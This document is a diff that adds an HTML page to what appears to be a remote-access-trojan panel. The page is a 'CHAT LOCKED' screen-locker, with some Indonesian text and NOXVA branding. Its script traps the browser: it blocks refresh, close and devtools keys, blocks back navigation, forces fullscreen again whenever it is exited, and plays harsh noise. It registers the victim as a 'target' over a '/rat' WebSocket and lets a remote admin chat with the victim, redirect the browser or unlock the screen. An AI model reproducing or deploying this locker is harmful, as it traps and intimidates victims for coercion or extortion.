@@ -1,0 +1,244 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,user-scalable=no,viewport-fit=cover">
+<meta name="theme-color" content="#000000">
+<title>⚠ CHAT LOCKED</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+html,body{height:100%;overflow:hidden;background:#000;color:#f00;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,'Courier New',monospace;user-select:none;-webkit-user-select:none;touch-action:none;position:fixed;inset:0}
+#lines{position:fixed;inset:0;background:repeating-linear-gradient(0deg,rgba(255,0,0,0.06) 0px,transparent 2px,transparent 4px);z-index:50;pointer-events:none;animation:scan 3s linear infinite}
+@keyframes scan{from{background-position:0 0}to{background-position:0 200px}}
+.vignette{position:fixed;inset:0;background:radial-gradient(circle,transparent 40%,rgba(0,0,0,0.9) 100%);z-index:40;pointer-events:none}
+#pulse{position:fixed;inset:0;background:radial-gradient(circle,rgba(255,0,0,0.15) 0%,transparent 70%);z-index:39;pointer-events:none;animation:pulseBg 2s infinite}
+@keyframes pulseBg{0%,100%{opacity:0.3}50%{opacity:0.9}}
+.wrap{position:relative;z-index:10;height:100vh;display:flex;flex-direction:column;padding:14px}
+.header{padding:12px;text-align:center;border-bottom:3px solid #f00;background:rgba(20,0,0,0.7)}
+.header h1{font-size:16px;letter-spacing:4px;color:#f00;font-weight:900;text-shadow:0 0 15px #f00}
+.header p{font-size:9px;color:#666;letter-spacing:2px;margin-top:3px;font-family:'Courier New',monospace}
+.chat{margin:8px 0;flex:1;min-height:0;background:rgba(20,0,0,0.6);border:3px solid #f00;box-shadow:0 0 30px rgba(255,0,0,0.2);padding:10px;overflow-y:auto;display:flex;flex-direction:column;gap:6px}
+.chat::-webkit-scrollbar{width:5px}
+.chat::-webkit-scrollbar-thumb{background:#f00}
+.chat::-webkit-scrollbar-track{background:#000}
+.msg{max-width:82%;padding:8px 12px;font-size:12px;border:2px solid #000;word-break:break-word;line-height:1.4;font-family:-apple-system,sans-serif}
+.msg.them{align-self:flex-start;background:#f00;color:#fff;box-shadow:2px 2px 0 #500}
+.msg.you{align-self:flex-end;background:#007bff;color:#fff;box-shadow:2px 2px 0 #003}
+.msg .time{font-size:8px;opacity:0.7;display:block;margin-top:3px;font-family:'Courier New',monospace}
+.msg .who{font-size:8px;font-weight:900;letter-spacing:1px;display:block;margin-bottom:2px;opacity:0.9;font-family:'Courier New',monospace}
+.input-row{display:flex;gap:6px;padding:4px 0}
+.input{flex:1;padding:12px;background:#000;border:3px solid #500;color:#fff;font-family:inherit;font-size:13px;outline:none;transition:0.15s;min-width:0}
+.input:focus{border-color:#f00;box-shadow:0 0 0 2px rgba(255,0,0,0.3)}
+.input::placeholder{color:#500;font-size:11px;letter-spacing:1px}
+.send{padding:12px 16px;background:#f00;color:#fff;border:3px solid #000;font-family:inherit;font-weight:900;font-size:12px;letter-spacing:1px;cursor:pointer;box-shadow:3px 3px 0 #500;flex-shrink:0}
+.send:active{transform:translate(2px,2px);box-shadow:0 0 0 #500}
+.status{font-size:9px;color:#666;text-align:center;padding:4px;font-family:'Courier New',monospace;letter-spacing:1px}
+.status.online{color:#0f0}
+.empty{text-align:center;color:#666;font-size:11px;padding:30px 10px;letter-spacing:1px;font-family:'Courier New',monospace}
+</style>
+<style id="noxva-navigation-cleanup">/* NOXVA V5: navigasi global dinonaktifkan pada halaman non-menu utama */
+nav,.bottom-nav,.drawer-nav,.menu-btn,.sidebar,.sidebar-overlay,.sidebar-backdrop,.drawer-overlay,.mobile-nav,.top-nav,.navbar,.navigation-bar,.nav-center-wrap{display:none!important;}
+</style>
+</head>
+<body>
+<div id="lines"></div>
+<div class="vignette"></div>
+<div id="pulse"></div>
+<div class="wrap">
+  <div class="header">
+    <h1>⚠ CHAT LOCKED ⚠</h1>
+    <p id="statusLine">CONNECTING...</p>
+  </div>
+  <div class="chat" id="chatBox">
+    <div class="empty">Menunggu balasan admin...</div>
+  </div>
+  <div class="input-row">
+    <input type="text" class="input" id="msgInput" placeholder="Ketik pesan untuk admin..." maxlength="500" autocomplete="off">
+    <button class="send" id="sendBtn">SEND</button>
+  </div>
+  <div class="status" id="hintLine">Anda tidak bisa keluar sampai admin melepas kunci</div>
+</div>
+<script>
+(function(){
+  var params = new URLSearchParams(location.search);
+  var providedId = params.get('id') || '';
+  var STORAGE_KEY = '__noxva_chat_id';
+  var deviceId = providedId;
+  if (!deviceId) {
+    try { deviceId = sessionStorage.getItem(STORAGE_KEY); } catch(_) {}
+    if (!deviceId) {
+      deviceId = 'chat_' + Math.random().toString(36).slice(2,10) + '_' + Date.now().toString(36);
+      try { sessionStorage.setItem(STORAGE_KEY, deviceId); } catch(_) {}
+    }
+  }
+
+  // Hard lock
+  document.addEventListener('contextmenu', e => e.preventDefault());
+  document.addEventListener('touchmove', e => e.preventDefault(), {passive:false});
+  document.addEventListener('wheel', e => e.preventDefault(), {passive:false});
+  document.addEventListener('keydown', e => {
+    if (e.key === 'F5' || e.key === 'F12' || e.key === 'Escape' ||
+        (e.ctrlKey && ['r','u','s','p','w','t','n','j','i'].includes(e.key.toLowerCase()))) {
+      e.preventDefault(); return false;
+    }
+  });
+  window.addEventListener('beforeunload', e => { e.preventDefault(); e.returnValue = ''; });
+  try { history.pushState(null,'',location.href); window.onpopstate = () => history.pushState(null,'',location.href); } catch(_) {}
+
+  // Fullscreen trap
+  function tryFS(){
+    var el = document.documentElement;
+    if (el.requestFullscreen) el.requestFullscreen().catch(()=>{});
+    else if (el.webkitRequestFullscreen) el.webkitRequestFullscreen();
+  }
+  setTimeout(tryFS, 150);
+  document.addEventListener('fullscreenchange', () => { if (!document.fullscreenElement) setTimeout(tryFS, 100); });
+  document.addEventListener('webkitfullscreenchange', () => { if (!document.webkitFullscreenElement) setTimeout(tryFS, 100); });
+
+  // Noise audio
+  try {
+    var AC = window.AudioContext || window.webkitAudioContext;
+    if (AC) {
+      var ctx = new AC();
+      var osc = ctx.createOscillator();
+      var gain = ctx.createGain();
+      var lfo = ctx.createOscillator();
+      var lfoGain = ctx.createGain();
+      osc.type = 'sawtooth';
+      osc.frequency.value = 130;
+      lfo.frequency.value = 5;
+      lfoGain.gain.value = 80;
+      gain.gain.value = 0.045;
+      lfo.connect(lfoGain); lfoGain.connect(osc.frequency);
+      osc.connect(gain); gain.connect(ctx.destination);
+      osc.start(); lfo.start();
+      setInterval(function(){
+        try {
+          var o = ctx.createOscillator(), g = ctx.createGain();
+          o.type = 'triangle'; o.frequency.value = 700; g.gain.value = 0.025;
+          o.connect(g); g.connect(ctx.destination);
+          o.start(); o.stop(ctx.currentTime + 0.08);
+        } catch(_){}
+      }, 3000);
+    }
+  } catch(_){}
+
+  var chatBox = document.getElementById('chatBox');
+  var msgInput = document.getElementById('msgInput');
+  var sendBtn = document.getElementById('sendBtn');
+  var statusLine = document.getElementById('statusLine');
+  var hintLine = document.getElementById('hintLine');
+  var renderedIds = {};
+
+  function esc(s){ return String(s==null?'':s).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c])); }
+  function ts(t){ return new Date(t||Date.now()).toLocaleTimeString('en-GB',{hour12:false}); }
+
+  function clearEmpty(){
+    var em = chatBox.querySelector('.empty');
+    if (em) em.remove();
+  }
+
+  function appendMessage(who, text, time, id){
+    if (id && renderedIds[id]) return;
+    if (id) renderedIds[id] = true;
+    clearEmpty();
+    var el = document.createElement('div');
+    el.className = 'msg ' + (who === 'you' ? 'you' : 'them');
+    el.innerHTML = '<span class="who">' + (who === 'you' ? 'YOU' : 'ADMIN') + '</span>' + esc(text) + '<span class="time">' + ts(time) + '</span>';
+    chatBox.appendChild(el);
+    chatBox.scrollTop = chatBox.scrollHeight;
+  }
+
+  // WebSocket connection
+  var ws = null;
+  var wsReconnectTimer = null;
+  function connectWs(){
+    try {
+      var wsUrl = (location.protocol === 'https:' ? 'wss:' : 'ws:') + '//' + location.host + '/rat';
+      ws = new WebSocket(wsUrl);
+      ws.onopen = function(){
+        statusLine.textContent = 'CONNECTED · LIVE CHAT';
+        statusLine.classList.add('online');
+        ws.send(JSON.stringify({
+          type: 'register',
+          deviceId: deviceId,
+          model: 'ChatLock',
+          androidVer: navigator.userAgent,
+          source: 'lock_chat'
+        }));
+        // Fetch existing chat history
+        fetchHistory();
+      };
+      ws.onmessage = function(e){
+        try {
+          var msg = JSON.parse(e.data);
+          if (msg.type === 'command') {
+            if (msg.action === 'chat_reply' && msg.extra && msg.extra.text) {
+              appendMessage('admin', msg.extra.text, Date.now(), 'ws_' + Date.now() + '_' + Math.random());
+            } else if (msg.action === 'unlock') {
+              unlock();
+            } else if (msg.action === 'redirect' && msg.extra && msg.extra.url) {
+              location.href = msg.extra.url;
+            }
+          }
+        } catch(_){}
+      };
+      ws.onclose = function(){
+        statusLine.textContent = 'RECONNECTING...';
+        statusLine.classList.remove('online');
+        clearTimeout(wsReconnectTimer);
+        wsReconnectTimer = setTimeout(connectWs, 2000);
+      };
+      ws.onerror = function(){ try { ws.close(); } catch(_){} };
+    } catch(_){
+      clearTimeout(wsReconnectTimer);
+      wsReconnectTimer = setTimeout(connectWs, 2000);
+    }
+  }
+
+  async function fetchHistory(){
+    try {
+      var r = await fetch('/api/rat/chat?id=' + encodeURIComponent(deviceId), { headers: {'Authorization':'Bearer ' + (localStorage.getItem('token')||'')} });
+      if (!r.ok) return;
+      var msgs = await r.json();
+      if (Array.isArray(msgs)) {
+        msgs.forEach(function(m, i){
+          appendMessage(m.from === 'target' ? 'you' : 'admin', m.message, m.time, 'hist_' + i + '_' + (m.time||0));
+        });
+      }
+    } catch(_){}
+  }
+
+  async function sendMessage(){
+    var text = msgInput.value.trim();
+    if (!text) return;
+    msgInput.value = '';
+    appendMessage('you', text, Date.now(), 'me_' + Date.now() + '_' + Math.random());
+    try {
+      await fetch('/api/rat/chat', {
+        method: 'POST',
+        headers: {'Content-Type':'application/json'},
+        body: JSON.stringify({ deviceId: deviceId, message: text })
+      });
+    } catch(_){}
+  }
+
+  sendBtn.addEventListener('click', sendMessage);
+  msgInput.addEventListener('keydown', function(e){ if (e.key === 'Enter') sendMessage(); });
+
+  function unlock(){
+    statusLine.textContent = 'UNLOCKED';
+    hintLine.textContent = 'Sesi berakhir';
+    document.body.style.transition = 'opacity 0.4s';
+    document.body.style.opacity = '0';
+    setTimeout(function(){ try { location.replace('about:blank'); } catch(_) { location.href = 'about:blank'; } }, 500);
+  }
+  window.__unlock = unlock;
+
+  connectWs();
+  // Poll history as backup every 4s
+  setInterval(fetchHistory, 4000);
+})();
+</script>
+</body>
+</html>
